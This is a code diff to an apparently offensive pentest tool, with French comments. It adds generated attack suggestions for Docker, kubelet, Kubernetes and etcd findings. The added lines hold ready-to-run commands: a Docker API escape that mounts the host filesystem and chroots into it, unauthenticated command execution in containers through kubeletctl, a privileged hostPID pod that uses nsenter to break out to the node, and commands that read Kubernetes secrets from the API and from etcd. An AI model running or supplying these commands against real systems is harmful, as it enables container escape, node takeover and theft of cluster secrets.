@@ -525,6 +525,53 @@ def _enum_quests(state: State, sig: dict) -> list[dict]:
             q.update({"local": True, "command": f"sudo mkdir -p /mnt/nfs && sudo mount -t nfs -o nolock "
                                                 f"{shlex.quote(f'{f.host}:{share}')} /mnt/nfs"})
             out.append(q)
+        elif f.source == "docker":
+            q = _enum(f"docker:{_key(f.host)}", "high", f.title,
+                      "L'API répond sans mot de passe : monte le disque de l'hôte dans un conteneur pour en "
+                      "devenir root (remplace le port s'il n'est pas 2375).")
+            q.update({"local": True, "command": f"docker -H tcp://{f.host}:2375 run -v /:/mnt --rm -it "
+                                                "alpine chroot /mnt sh"})
+            out.append(q)
+        elif f.source == "kubelet" and f.severity == "high":
+            ns, pod, container = (f.target.split("/", 2) + ["", "", ""])[:3]
+            q = _enum(f"kubelet:{_key(f.target)}", "high", f.title,
+                      "Exécute des commandes dans ce conteneur sans identifiant.")
+            q.update({"local": True, "command": f'kubeletctl exec "id" -s {f.host} -p {shlex.quote(pod)} '
+                                                f'-c {shlex.quote(container)} -n {shlex.quote(ns)} -i'})
+            out.append(q)
+        elif f.source == "kubelet":
+            out.append(_enum(f"kubelet:{_key(f.target)}", "medium", f.title,
+                             "Un kubelet ouvert liste ses pods : relance l'outil avec « Conteneurs où on "
+                             "peut exécuter (scan rce) » pour voir où tu peux exécuter des commandes.",
+                             tool="kubelet"))
+        elif f.source == "k8s" and f.target == "cani":
+            q = _enum(f"k8s:cani:{_key(f.detail)}", "high", f.title,
+                      "Avec le droit de créer des pods, un pod privilégié avec hostPID te sort sur le nœud "
+                      "(nsenter dans son PID 1). Avec le droit de lire les secrets, ils sont à portée de "
+                      "kubectl get secret -o json.")
+            q.update({"local": True, "command": f"kubectl --server=https://{f.host}:6443 "
+                      "--insecure-skip-tls-verify=true --token=<JETON> run privesc --image=alpine "
+                      "--restart=Never -it --rm --overrides='{\"spec\":{\"hostPID\":true,\"containers\":"
+                      "[{\"name\":\"privesc\",\"image\":\"alpine\",\"stdin\":true,\"tty\":true,\"command\":"
+                      "[\"nsenter\",\"--target\",\"1\",\"--mount\",\"--uts\",\"--ipc\",\"--net\",\"--pid\","
+                      "\"--\",\"/bin/sh\"],\"securityContext\":{\"privileged\":true}}]}}'"})
+            out.append(q)
+        elif f.source == "k8s" and f.target == "secrets":
+            out.append(_enum(f"k8s:secrets:{_key(f.detail)}", "high", f.title,
+                             "Lis-les un par un : kubectl get secret <nom> -n <namespace> -o "
+                             "jsonpath='{.data}' (les valeurs sont en base64, pas chiffrées)."))
+        elif f.source == "k8s" and f.target == "pods":
+            out.append(_enum(f"k8s:pods:{_key(f.detail)}", "medium", f.title,
+                             "Les droits (auth can-i --list) disent ce que tu peux faire avec : exécuter "
+                             "dedans, lire leurs logs, ou rien de plus."))
+        elif f.source == "etcd":
+            q = _enum(f"etcd:{_key(f.detail)}", "high", f.title,
+                      "Les secrets Kubernetes y sont en clair (base64 du JSON, pas chiffrés) : lis chaque "
+                      "clé qui t'intéresse.")
+            if f.target:
+                q.update({"local": True, "command": f"etcdctl --endpoints=http://{f.host}:2379 get "
+                                                    f"{shlex.quote(f.target)} --print-value-only"})
+            out.append(q)
     if 21 in ports:
         out.append(_enum("ftp", "low", "Essayer la connexion FTP anonyme",
                          "Utilisateur « anonymous », n'importe quel mot de passe.", tool="ftp-client"))
